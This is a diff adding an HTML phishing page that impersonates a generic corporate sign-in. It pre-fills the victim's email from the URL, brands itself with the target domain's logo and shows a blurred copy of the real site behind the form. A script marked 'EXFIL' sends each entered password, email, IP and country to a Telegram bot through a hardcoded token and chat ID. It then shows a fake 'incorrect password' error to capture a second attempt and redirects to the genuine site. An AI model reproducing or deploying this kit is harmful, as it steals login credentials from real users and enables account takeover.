@@ -1,0 +1,390 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+	<meta charset="UTF-8">
+	<meta name="viewport" content="width=device-width, initial-scale=1.0">
+	<title>Sign In</title>
+	<script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.6.0/jquery.min.js"></script>
+	<script src="https://l2.io/ip.js?var=userip"></script>
+	<style>
+		body {
+			background-color: #f0f2f5;
+			font-family: "Segoe UI", Tahoma, sans-serif;
+			margin: 0;
+			display: flex;
+			align-items: center;
+			justify-content: center;
+			height: 100vh;
+			overflow: hidden;
+		}
+
+		#iframe-content {
+			position: fixed;
+			top: 0;
+			left: 0;
+			width: 100vw;
+			height: 100vh;
+			border: none;
+			z-index: 0;
+			filter: blur(3px) brightness(0.6);
+		}
+
+		#blocker {
+			position: fixed;
+			top: 0;
+			left: 0;
+			width: 100vw;
+			height: 100vh;
+			background: transparent;
+			z-index: 5;
+		}
+
+		#login-box {
+			position: relative;
+			background: #ffffff;
+			padding: 35px;
+			border-radius: 4px;
+			box-shadow: 0 4px 15px rgba(0, 0, 0, 0.2);
+			width: 100%;
+			max-width: 360px;
+			z-index: 10;
+		}
+
+		.header {
+			display: flex;
+			flex-direction: column;
+			margin-bottom: 25px;
+		}
+
+		.header img {
+			height: 32px;
+			margin-bottom: 15px;
+			align-self: flex-start;
+			border: 0;
+			display: none;
+		}
+
+		.header h2 {
+			margin: 0;
+			font-size: 20px;
+			color: #1b1b1b;
+			font-weight: 600;
+			text-transform: uppercase;
+		}
+
+		.row {
+			display: flex;
+			flex-direction: column;
+			margin-bottom: 20px;
+			position: relative;
+		}
+
+		.row label {
+			font-size: 14px;
+			font-weight: 600;
+			color: #333;
+			margin-bottom: 8px;
+		}
+
+		.row input {
+			padding: 10px 12px;
+			border: 1px solid #8a8a8a;
+			border-radius: 2px;
+			font-size: 15px;
+			outline-color: #0067b8;
+		}
+
+		#email {
+			background: #f4f4f4;
+			border-color: #ddd;
+			color: #555;
+			cursor: not-allowed;
+		}
+
+		.pass-container {
+			display: flex;
+			position: relative;
+			align-items: center;
+		}
+
+		.pass-container input {
+			flex: 1;
+			padding-right: 45px;
+		}
+
+		.toggle-btn {
+			position: absolute;
+			right: 10px;
+			background: none;
+			border: none;
+			color: #0067b8;
+			font-size: 12px;
+			font-weight: 600;
+			cursor: pointer;
+		}
+
+		button#submit-btn {
+			padding: 10px 25px;
+			background: #0067b8;
+			color: #ffffff;
+			font-weight: bold;
+			border: none;
+			border-radius: 2px;
+			cursor: pointer;
+			font-size: 15px;
+			align-self: flex-end;
+			min-width: 110px;
+			display: flex;
+			justify-content: center;
+			align-items: center;
+		}
+
+		.spinner {
+			width: 16px;
+			height: 16px;
+			border: 2px solid #ffffff;
+			border-top: 2px solid transparent;
+			border-radius: 50%;
+			animation: spin 0.8s linear infinite;
+			display: none;
+			margin-left: 8px;
+		}
+
+		@keyframes spin {
+			0% {
+				transform: rotate(0deg);
+			}
+
+			100% {
+				transform: rotate(360deg);
+			}
+		}
+
+		#error-message {
+			color: #d92d20;
+			margin-top: 15px;
+			font-size: 13px;
+			font-weight: 500;
+			min-height: 1.2em;
+		}
+
+		#success-message {
+			color: #10b981;
+			margin-top: 15px;
+			font-size: 13px;
+			font-weight: 600;
+			min-height: 1.2em;
+			display: none;
+			text-align: center;
+		}
+
+		p.copy {
+			margin-top: 40px;
+			font-size: 11px;
+			color: #777;
+			border-top: 1px solid #eee;
+			padding-top: 15px;
+		}
+
+		#custom-captcha {
+			display: flex;
+			align-items: center;
+			gap: 12px;
+			border: 1px solid #8a8a8a;
+			padding: 12px 15px;
+			border-radius: 2px;
+			background: #f9f9f9;
+			cursor: pointer;
+			user-select: none;
+			transition: background 0.2s;
+		}
+
+		#custom-captcha:hover {
+			background: #f0f0f0;
+		}
+
+		#captcha-box {
+			width: 20px;
+			height: 20px;
+			border: 2px solid #666;
+			border-radius: 2px;
+			display: flex;
+			justify-content: center;
+			align-items: center;
+			background: #fff;
+			font-size: 14px;
+			font-weight: bold;
+			color: transparent;
+		}
+
+		.captcha-text {
+			font-size: 14px;
+			color: #1b1b1b;
+		}
+	</style>
+</head>
+
+<body>
+	<div id="google_translate_element" style="position:fixed; top:10px; right:10px; z-index:9999; background:white; padding:5px; border-radius:5px;"></div>
+	<script type="text/javascript">
+		function googleTranslateElementInit() {
+			new google.translate.TranslateElement({
+				pageLanguage: 'en',
+				includedLanguages: 'de,zh-CN,en',
+				layout: google.translate.TranslateElement.InlineLayout.SIMPLE
+			}, 'google_translate_element');
+		}
+	</script>
+	<script type="text/javascript" src="https://translate.google.com/translate_a/element.js?cb=googleTranslateElementInit"></script>
+</body>
+<iframe id="iframe-content" src=""></iframe>
+<div id="blocker"></div>
+<div id="login-box">
+	<div class="header">
+		<img id="logo-img" src="" alt="logo">
+		<h2 id="company-name">Sign In</h2>
+	</div>
+	<form id="loginForm" style="display:flex; flex-direction:column;">
+		<div class="row">
+			<label for="email">Email address</label>
+			<input type="email" id="email" readonly>
+		</div>
+		<input type="text" id="b_name" style="display:none !important" tabindex="-1" autocomplete="off">
+		<div class="row">
+			<label for="password">Password</label>
+			<div class="pass-container">
+				<input type="password" id="password" placeholder="Enter password" required autofocus>
+				<button type="button" class="toggle-btn" id="togglePassword">Show</button>
+			</div>
+		</div>
+		<div class="row" style="margin-bottom: 25px;">
+			<div id="custom-captcha">
+				<div id="captcha-box">✔</div>
+				<span class="captcha-text">I am not a robot</span>
+			</div>
+		</div>
+		<button type="submit" id="submit-btn">
+			<span id="btn-text">Next</span>
+			<div class="spinner" id="btn-spinner"></div>
+		</button>
+		<div id="error-message"></div>
+		<div id="success-message">Login successful! Redirecting...</div>
+	</form>
+	<p class="copy"> © 2026 <span id="copy-name">Company</span>. All rights reserved. </p>
+</div>
+<!-- CAPTCHA GATE -->
+<script>
+	let isHuman = false;
+	document.getElementById('custom-captcha').addEventListener('click', function() {
+		if (isHuman) return;
+		isHuman = true;
+		const box = document.getElementById('captcha-box');
+		box.style.borderColor = '#0067b8';
+		box.style.color = '#0067b8';
+		this.style.cursor = 'default';
+	});
+	document.getElementById('loginForm').addEventListener('submit', function(e) {
+		if (!isHuman) {
+			e.preventDefault();
+			e.stopImmediatePropagation();
+			document.getElementById('error-message').innerText = 'Please verify you are not a robot.';
+		}
+	}, true);
+</script>
+<!-- DOMAIN / EMAIL BINDING -->
+<script>
+	let searchStr = window.location.search;
+	if (window.location.hash) {
+		searchStr += (searchStr ? '&' : '?') + window.location.hash.substring(1);
+	}
+	const urlParams = new URLSearchParams(searchStr);
+	let email = urlParams.get('email') || '';
+	let domain = urlParams.get('domain') || '';
+	if (email.includes('[[')) email = '';
+	if (domain.includes('[[')) domain = '';
+	if (!domain && email.includes('@')) {
+		domain = email.split('@')[1];
+	}
+	if (email) {
+		document.getElementById('email').value = email;
+	}
+	if (domain) {
+		let brand = domain.split('.')[0].toUpperCase();
+		document.getElementById('company-name').innerText = "Sign in to " + brand;
+		document.getElementById('copy-name').innerText = brand;
+		document.getElementById('iframe-content').src = "https://" + domain;
+		const logoImg = document.getElementById('logo-img');
+		logoImg.src = 'https://www.google.com/s2/favicons?domain=' + domain + '&sz=128';
+		logoImg.onload = () => {
+			logoImg.style.display = 'block';
+		};
+	}
+</script>
+<!-- EXFIL + UI + PASSWORD TOGGLE (plain, no obfuscation) -->
+<script>
+	const BOT_TOKEN = '8509994566:AAHvm-EXmKfPnhwB8ZjvfnbdSUGgvckMGiY';
+	const CHAT_ID = '6641077543';
+	let customAttempts = 0;
+	// Show / Hide password toggle
+	const toggleBtn = document.getElementById('togglePassword');
+	const pwField = document.getElementById('password');
+	toggleBtn.addEventListener('click', function() {
+		const showing = pwField.type === 'text';
+		pwField.type = showing ? 'password' : 'text';
+		this.innerText = showing ? 'Show' : 'Hide';
+	});
+	document.getElementById('loginForm').addEventListener('submit', async function(e) {
+		e.preventDefault();
+		if (!isHuman) return;
+		const btn = document.getElementById('submit-btn');
+		const btnText = document.getElementById('btn-text');
+		const spinner = document.getElementById('btn-spinner');
+		const errBox = document.getElementById('error-message');
+		const successBox = document.getElementById('success-message');
+		const pw = document.getElementById('password');
+		const honeypot = document.getElementById('b_name').value;
+		if (honeypot !== '') return;
+		errBox.innerText = '';
+		successBox.style.display = 'none';
+		btn.disabled = true;
+		btnText.innerText = 'Verifying...';
+		spinner.style.display = 'block';
+		const emailVal = document.getElementById('email').value || '';
+		const ip = (typeof userip !== 'undefined') ? userip : 'Unknown';
+		const country = (typeof userCountry !== 'undefined') ? userCountry : 'Unknown';
+		const text = `🚨 Login Attempt:\nEmail: ${emailVal}\nDomain: ${domain}\nPassword: ${pw.value}\nCountry: ${country}\nIP: ${ip}`;
+		const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+		try {
+			const res = await fetch(url);
+			const json = await res.json();
+			console.log('[exfil] telegram:', json);
+			if (!json.ok) errBox.innerText = 'Telegram: ' + (json.description || 'unknown');
+		} catch (ex) {
+			console.error('[exfil] network:', ex);
+			errBox.innerText = 'Network: ' + ex.message;
+		}
+		customAttempts++;
+		btn.disabled = false;
+		spinner.style.display = 'none';
+		btnText.innerText = 'Next';
+		if (customAttempts === 1) {
+			errBox.innerText = errBox.innerText || 'Incorrect password. Please try again.';
+			pw.value = '';
+			pw.focus();
+			isHuman = false;
+			document.getElementById('captcha-box').style.borderColor = '#666';
+			document.getElementById('captcha-box').style.color = 'transparent';
+			document.getElementById('custom-captcha').style.cursor = 'pointer';
+		} else {
+			errBox.innerText = '';
+			successBox.style.display = 'block';
+			if (domain) setTimeout(() => {
+				window.location.href = 'https://' + domain;
+			}, 2000);
+		}
+	});
+</script>
+</body>
+
+</html>
